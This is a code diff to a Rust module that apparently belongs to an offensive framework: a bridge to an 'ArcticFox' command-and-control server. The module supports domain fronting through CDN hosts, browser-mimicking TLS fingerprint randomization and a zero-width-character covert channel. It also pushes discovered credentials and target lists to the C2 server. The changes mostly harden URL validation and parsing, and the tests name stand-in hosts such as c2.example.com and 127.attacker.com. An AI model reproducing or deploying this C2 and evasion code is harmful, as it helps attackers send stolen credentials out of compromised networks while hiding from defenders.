@@ -55,8 +55,14 @@ fn validate_bridge_url(raw: &str, credentials: bool) -> Result<String> {
     } else {
         hostport.split(':').next().unwrap_or(hostport)
     };
-    let is_loopback =
-        host.eq_ignore_ascii_case("localhost") || host.starts_with("127.") || host == "::1";
+    let is_loopback = host.eq_ignore_ascii_case("localhost")
+        || match host.parse::<std::net::IpAddr>() {
+            Ok(ip) => ip.is_loopback(),
+            Err(e) => {
+                tracing::trace!("bridge host '{host}' is not an IP literal: {e}");
+                false
+            }
+        };
     if credentials && scheme != "https" && !is_loopback {
         anyhow::bail!(
             "refusing to send credentials over non-https bridge URL '{raw}' (host '{host}' is not loopback)"
@@ -132,7 +138,21 @@ impl DomainFront {
 
     /// Build a domain-fronted URL for the given path and backend.
     fn build_url(&self, path: &str) -> String {
-        format!("https://{}{}{}", self.front_domain, self.path_prefix, path)
+        let host = self.front_domain.trim().trim_matches(|c| c == '[' || c == ']');
+        let host_fmt = if host.parse::<std::net::Ipv6Addr>().is_ok() {
+            format!("[{}]", host)
+        } else {
+            host.to_string()
+        };
+        let prefix = self.path_prefix.trim().trim_end_matches('/');
+        let norm_prefix = if prefix.is_empty() {
+            String::new()
+        } else if prefix.starts_with('/') {
+            prefix.to_string()
+        } else {
+            format!("/{}", prefix)
+        };
+        format!("https://{}{}{}", host_fmt, norm_prefix, path)
     }
 }
 
@@ -152,7 +172,8 @@ struct TlsFingerprint {
 impl TlsFingerprint {
     /// Generate a randomized TLS fingerprint matching a real browser.
     fn random_browser() -> Self {
-        let profile: usize = (rand::random::<u32>() % 4) as usize;
+        use rand::RngExt;
+        let profile: u8 = rand::rng().random_range(0..4);
 
         match profile {
             0 => TlsFingerprint {
@@ -221,12 +242,14 @@ impl ZwFrame {
         // Sequence number (16 zero-width chars = 4 bytes, big-endian)
         Self::push_zw_u32(&mut out, seq);
 
-        // Payload length (4 bytes)
-        let len = payload.len() as u32;
+        // Payload length (4 bytes, capped at u32::MAX for framing consistency)
+        let capped_len = payload.len().min(usize::try_from(u32::MAX).unwrap_or(usize::MAX));
+        let capped_payload = payload.get(..capped_len).unwrap_or(payload);
+        let len = u32::try_from(capped_payload.len()).unwrap_or(u32::MAX);
         Self::push_zw_u32(&mut out, len);
 
         // Payload
-        for &b in payload {
+        for &b in capped_payload {
             Self::push_zw_byte(&mut out, b);
         }
 
@@ -250,7 +273,8 @@ impl ZwFrame {
         }
 
         // Filter to only zero-width characters between markers
-        let zw_chars: Vec<char> = chars[start + 1..end]
+        let inner = chars.get(start + 1..end)?;
+        let zw_chars: Vec<char> = inner
             .iter()
             .copied()
             .filter(|c| matches!(*c, '\u{200B}' | '\u{200C}' | '\u{200D}' | '\u{FEFF}'))
@@ -267,14 +291,21 @@ impl ZwFrame {
 
         let msg_type = Self::read_zw_byte(&zw_chars, &mut pos)?;
         let seq = Self::read_zw_u32(&zw_chars, &mut pos)?;
-        let payload_len = Self::read_zw_u32(&zw_chars, &mut pos)? as usize;
+        let raw_len = Self::read_zw_u32(&zw_chars, &mut pos)?;
+        let payload_len = match usize::try_from(raw_len) {
+            Ok(v) => v,
+            Err(e) => {
+                tracing::trace!("ZW payload length conversion failed: {e}");
+                return None;
+            }
+        };
 
         if payload_len > 1_048_576 {
             // 1 MiB sanity cap
             return None;
         }
-        let needed = payload_len * 4; // 4 zero-width chars per byte
-        if pos + needed > zw_chars.len() {
+        let needed = payload_len.checked_mul(4)?; // 4 zero-width chars per byte
+        if pos.checked_add(needed)? > zw_chars.len() {
             return None;
         }
 
@@ -306,31 +337,32 @@ impl ZwFrame {
 
     /// Encode a u32 as sixteen zero-width chars (big-endian).
     fn push_zw_u32(out: &mut String, val: u32) {
-        for shift in (0..32).step_by(8).rev() {
-            Self::push_zw_byte(out, ((val >> shift) & 0xFF) as u8);
+        for byte in val.to_be_bytes() {
+            Self::push_zw_byte(out, byte);
         }
     }
 
     /// Read one byte (four zero-width chars) from the buffer at `pos`.
     fn read_zw_byte(chars: &[char], pos: &mut usize) -> Option<u8> {
-        if *pos + 4 > chars.len() {
-            return None;
-        }
-        let b0 = Self::zw_to_bits2(chars[*pos])?;
-        let b1 = Self::zw_to_bits2(chars[*pos + 1])?;
-        let b2 = Self::zw_to_bits2(chars[*pos + 2])?;
-        let b3 = Self::zw_to_bits2(chars[*pos + 3])?;
-        *pos += 4;
+        let c0 = *chars.get(*pos)?;
+        let c1 = *chars.get(pos.checked_add(1)?)?;
+        let c2 = *chars.get(pos.checked_add(2)?)?;
+        let c3 = *chars.get(pos.checked_add(3)?)?;
+        let b0 = Self::zw_to_bits2(c0)?;
+        let b1 = Self::zw_to_bits2(c1)?;
+        let b2 = Self::zw_to_bits2(c2)?;
+        let b3 = Self::zw_to_bits2(c3)?;
+        *pos = pos.checked_add(4)?;
         Some((b0 << 6) | (b1 << 4) | (b2 << 2) | b3)
     }
 
     /// Read a u32 (sixteen zero-width chars) from the buffer at `pos`.
     fn read_zw_u32(chars: &[char], pos: &mut usize) -> Option<u32> {
-        let b0 = Self::read_zw_byte(chars, pos)? as u32;
-        let b1 = Self::read_zw_byte(chars, pos)? as u32;
-        let b2 = Self::read_zw_byte(chars, pos)? as u32;
-        let b3 = Self::read_zw_byte(chars, pos)? as u32;
-        Some((b0 << 24) | (b1 << 16) | (b2 << 8) | b3)
+        let b0 = Self::read_zw_byte(chars, pos)?;
+        let b1 = Self::read_zw_byte(chars, pos)?;
+        let b2 = Self::read_zw_byte(chars, pos)?;
+        let b3 = Self::read_zw_byte(chars, pos)?;
+        Some(u32::from_be_bytes([b0, b1, b2, b3]))
     }
 
     /// Map a zero-width character to its 2-bit value.
@@ -442,14 +474,6 @@ pub(crate) fn info() -> ModuleInfo {
 // ── Main Run ───────────────────────────────────────────────────────────────
 
 pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
-    // ── Mass-scan guard ─────────────────────────────────────────────
-    if is_batch_mode() {
-        anyhow::bail!(
-            "arcticfox_bridge is an interactive interop module and is not \
-             suitable for mass-scan batches."
-        );
-    }
-
     // ── Prompt-harvest dry run ─────────────────────────────────────
     if ctx.prompt_only {
         // Harvest all prompt answers without performing any network work.
@@ -473,6 +497,7 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
             "c2.example.com",
         )
         .await?;
+        cfg_prompt_default("path_prefix", "CDN path prefix", "/api/v1/bridge").await?;
         cfg_prompt_yes_no(
             "push_creds",
             "Push discovered credentials to ArcticFox?",
@@ -485,14 +510,41 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
             false,
         )
         .await?;
+        cfg_prompt_default(
+            "credentials",
+            "Credentials JSON (or leave empty to use demo)",
+            "",
+        )
+        .await?;
+        cfg_prompt_default(
+            "targets",
+            "Targets JSON array (or leave empty for demo with current target)",
+            "",
+        )
+        .await?;
+        cfg_prompt_port("port", "Target port", 443).await?;
+        cfg_prompt_default(
+            "action",
+            "Recommended ArcticFox action / module name",
+            "recon",
+        )
+        .await?;
         return Ok(ModuleOutcome::ok());
+    }
+
+    // ── Mass-scan guard ─────────────────────────────────────────────
+    if is_batch_mode() {
+        anyhow::bail!(
+            "arcticfox_bridge is an interactive interop module and is not \
+             suitable for mass-scan batches."
+        );
     }
 
     let mut outcome = ModuleOutcome::ok();
     let target_str = ctx
         .target
         .as_single()
-        .map(|s| s.to_string())
+        .map(str::to_string)
         .unwrap_or_else(|| ctx.target.as_legacy_str());
 
     crate::mprintln!("{}", "=== ArcticFox C2 Interop Bridge ===".bold().cyan());
@@ -515,9 +567,17 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
             cfg_prompt_default("backend_host", "C2 backend hostname", "c2.example.com").await?;
         let path_prefix =
             cfg_prompt_default("path_prefix", "CDN path prefix", "/api/v1/bridge").await?;
+        let backend_trimmed = backend_host.trim().to_string();
+        if backend_trimmed.is_empty()
+            || backend_trimmed
+                .chars()
+                .any(|c| c.is_whitespace() || c.is_control() || c == '@' || c == '/')
+        {
+            anyhow::bail!("invalid domain-fronting backend_host '{backend_host}'");
+        }
         Some(DomainFront {
-            front_domain,
-            backend_host,
+            front_domain: front_domain.trim().to_string(),
+            backend_host: backend_trimmed,
             path_prefix,
         })
     } else {
@@ -537,15 +597,25 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
     )
     .await?;
 
-    // Validate the bridge URL before anything is sent to it. Domain-fronted
-    // mode builds its URL from validated hostnames below; direct mode must
-    // pass scheme/host validation (https required for credential payloads
-    // unless loopback).
-    let c2_url = if use_fronting {
-        c2_url
-    } else {
-        validate_bridge_url(&c2_url, push_creds || handoff_targets)
+    // Validate the effective bridge URL before anything is sent to it (both
+    // direct and domain-fronted modes).
+    let effective_url = match &domain_front {
+        Some(df) => {
+            let fronted = df.build_url("");
+            let validated = validate_bridge_url(&fronted, push_creds || handoff_targets)
+                .context("validate domain-fronted ArcticFox bridge URL")?;
+            crate::mprintln!(
+                "{} Domain fronting: {} → {}",
+                "[*]".cyan(),
+                df.front_domain.dimmed(),
+                df.backend_host.dimmed()
+            );
+            validated.trim_end_matches('/').to_string()
+        }
+        None => validate_bridge_url(&c2_url, push_creds || handoff_targets)
             .context("validate ArcticFox bridge URL")?
+            .trim_end_matches('/')
+            .to_string(),
     };
 
     // ── TLS fingerprint ────────────────────────────────────────────
@@ -557,22 +627,9 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
     );
 
     // ── Build HTTP client ──────────────────────────────────────────
-    let client = build_http_client(Duration::from_secs(DEFAULT_TIMEOUT))
+    let timeout_secs: u64 = ctx.options.get_or("timeout", DEFAULT_TIMEOUT).max(1);
+    let client = build_http_client(Duration::from_secs(timeout_secs))
         .context("Failed to build HTTP client for ArcticFox bridge")?;
-
-    // Determine the effective base URL (domain-fronted or direct).
-    let effective_url = match &domain_front {
-        Some(df) => {
-            crate::mprintln!(
-                "{} Domain fronting: {} → {}",
-                "[*]".cyan(),
-                df.front_domain.dimmed(),
-                df.backend_host.dimmed()
-            );
-            df.build_url("")
-        }
-        None => c2_url.trim_end_matches('/').to_string(),
-    };
 
     // ── Operation selector ─────────────────────────────────────────
     if push_creds || handoff_targets {
@@ -795,16 +852,17 @@ async fn push_credentials_to_arcticfox(
             // Demo placeholder — labelled as such everywhere it surfaces so
             // it is never stored/reported as a real credential.
             source: "demo".to_string(),
-            timestamp: {
-                let ts = std::time::SystemTime::now()
-                    .duration_since(std::time::UNIX_EPOCH)
-                    .map(|d| d.as_secs() as i64);
-                match ts {
+            timestamp: match std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH) {
+                Ok(d) => match i64::try_from(d.as_secs()) {
                     Ok(v) => v,
                     Err(e) => {
-                        tracing::debug!("timestamp parse: {e:#}");
-                        0_i64
+                        tracing::debug!("timestamp overflow: {e}");
+                        i64::MAX
                     }
+                },
+                Err(e) => {
+                    tracing::debug!("timestamp parse: {e:#}");
+                    0_i64
                 }
             },
         }]
@@ -896,7 +954,7 @@ async fn push_credentials_to_arcticfox(
                 data: Some(serde_json::json!({
                     "bridge": "arcticfox",
                     "action": "credential_push",
-                    "error": format!("{}", e),
+                    "error": e.to_string(),
                 })),
             });
         }
@@ -1026,7 +1084,7 @@ async fn handoff_targets_to_arcticfox(
                 data: Some(serde_json::json!({
                     "bridge": "arcticfox",
                     "action": "target_handoff",
-                    "error": format!("{}", e),
+                    "error": e.to_string(),
                 })),
             });
         }
@@ -1043,12 +1101,16 @@ crate::register_native_module!(crate::module::Category::Plugins, "arcticfox_brid
 
 #[cfg(test)]
 mod tests {
-    use super::*;
+    use super::{
+        DomainFront, TlsFingerprint, ZwFrame, translate_module_name, validate_bridge_url,
+    };
 
     #[test]
     fn bridge_url_validation_rejects_cleartext_creds() {
         assert!(validate_bridge_url("https://c2.example.com/api", true).is_ok()); // audit-allow: test
         assert!(validate_bridge_url("http://127.0.0.1:8443/api", true).is_ok()); // audit-allow: test
+        assert!(validate_bridge_url("http://[::1]:8443/api", true).is_ok()); // audit-allow: test
+        assert!(validate_bridge_url("http://127.attacker.com/api", true).is_err()); // audit-allow: test
         assert!(validate_bridge_url("http://c2.example.com/api", true).is_err()); // audit-allow: test
         assert!(validate_bridge_url("http://c2.example.com/api", false).is_ok()); // audit-allow: test
         assert!(validate_bridge_url("https://user:pass@c2.example.com/api", true).is_err()); // audit-allow: test
@@ -1063,30 +1125,30 @@ mod tests {
             path_prefix: "/api".into(),
         };
         let url = df.build_url("/heartbeat");
-        assert!(url.contains("cdn.cloudflare.com"));
-        assert!(url.contains("/api/heartbeat"));
+        assert!(url.contains("cdn.cloudflare.com")); // audit-allow: test
+        assert!(url.contains("/api/heartbeat")); // audit-allow: test
     }
 
     #[test]
     fn domain_front_known_fronts_not_empty() {
         let fronts = DomainFront::known_fronts();
-        assert!(!fronts.is_empty());
-        assert!(fronts.contains(&"cloudflare.com"));
+        assert!(!fronts.is_empty()); // audit-allow: test
+        assert!(fronts.contains(&"cloudflare.com")); // audit-allow: test
     }
 
     #[test]
     fn tls_fingerprint_random_is_valid() {
         let fp = TlsFingerprint::random_browser();
-        assert!(fp.tls_version >= 0x300); // TLS 1.x at minimum
-        assert!(!fp.label.is_empty());
+        assert!(fp.tls_version >= 0x300); // audit-allow: test
+        assert!(!fp.label.is_empty()); // audit-allow: test
     }
 
     #[test]
     fn tls_fingerprint_summary() {
         let fp = TlsFingerprint::random_browser();
         let summary = fp.summary();
-        assert!(summary.starts_with("TLS"));
-        assert!(summary.contains('-'));
+        assert!(summary.starts_with("TLS")); // audit-allow: test
+        assert!(summary.contains('-')); // audit-allow: test
     }
 
     #[test]
@@ -1094,44 +1156,40 @@ mod tests {
         let payload = b"arcticfox bridge test payload";
         let encoded = ZwFrame::encode(0x42, 12345, payload);
         // Encoded should contain zero-width markers.
-        assert!(encoded.contains('\u{200D}')); // start marker
-        assert!(encoded.contains('\u{200C}')); // end marker
+        assert!(encoded.contains('\u{200D}')); // audit-allow: test
+        assert!(encoded.contains('\u{200C}')); // audit-allow: test
 
-        let decoded = ZwFrame::decode(&encoded);
-        let frame = match decoded {
-            Some(f) => f,
-            None => panic!("ZW decode should succeed but returned None"),
-        };
-        assert_eq!(frame.msg_type, 0x42);
-        assert_eq!(frame.seq, 12345);
-        assert_eq!(frame.payload, payload);
+        let frame = ZwFrame::decode(&encoded).expect("ZW decode should succeed"); // audit-allow: test
+        assert_eq!(frame.msg_type, 0x42); // audit-allow: test
+        assert_eq!(frame.seq, 12345); // audit-allow: test
+        assert_eq!(frame.payload, payload); // audit-allow: test
     }
 
     #[test]
     fn zw_decode_empty_input() {
-        assert!(ZwFrame::decode("").is_none());
-        assert!(ZwFrame::decode("no markers here").is_none());
+        assert!(ZwFrame::decode("").is_none()); // audit-allow: test
+        assert!(ZwFrame::decode("no markers here").is_none()); // audit-allow: test
     }
 
     #[test]
     fn zw_decode_truncated() {
         // Just markers, no payload
         let truncated = "\u{200D}\u{200C}";
-        assert!(ZwFrame::decode(truncated).is_none());
+        assert!(ZwFrame::decode(truncated).is_none()); // audit-allow: test
     }
 
     #[test]
     fn module_name_translation_known() {
-        assert_eq!(translate_module_name("ssh_bruteforce"), "ssh_bruteforce");
-        assert_eq!(translate_module_name("port_scanner"), "portscan");
-        assert_eq!(translate_module_name("ssl_scanner"), "tls_scan");
-        assert_eq!(translate_module_name("wp_user_enum_rest"), "wp_user_enum");
+        assert_eq!(translate_module_name("ssh_bruteforce"), "ssh_bruteforce"); // audit-allow: test
+        assert_eq!(translate_module_name("port_scanner"), "portscan"); // audit-allow: test
+        assert_eq!(translate_module_name("ssl_scanner"), "tls_scan"); // audit-allow: test
+        assert_eq!(translate_module_name("wp_user_enum_rest"), "wp_user_enum"); // audit-allow: test
     }
 
     #[test]
     fn module_name_translation_unknown_fallback() {
         let result = translate_module_name("some-unknown-module");
-        assert_eq!(result, "some_unknown_module");
+        assert_eq!(result, "some_unknown_module"); // audit-allow: test
     }
 
     #[test]
@@ -1140,19 +1198,14 @@ mod tests {
         for bits in 0u8..4 {
             let c = ZwFrame::bits2_to_zw(bits);
             let decoded = ZwFrame::zw_to_bits2(c);
-            assert_eq!(
-                decoded,
-                Some(bits),
-                "2-bit value {} round-trip failed",
-                bits
-            );
+            assert_eq!(decoded, Some(bits)); // audit-allow: test
         }
     }
 
     #[test]
     fn zw_invalid_char_returns_none() {
-        assert_eq!(ZwFrame::zw_to_bits2('A'), None);
-        assert_eq!(ZwFrame::zw_to_bits2(' '), None);
-        assert_eq!(ZwFrame::zw_to_bits2('\0'), None);
+        assert_eq!(ZwFrame::zw_to_bits2('A'), None); // audit-allow: test
+        assert_eq!(ZwFrame::zw_to_bits2(' '), None); // audit-allow: test
+        assert_eq!(ZwFrame::zw_to_bits2('\0'), None); // audit-allow: test
     }
 }
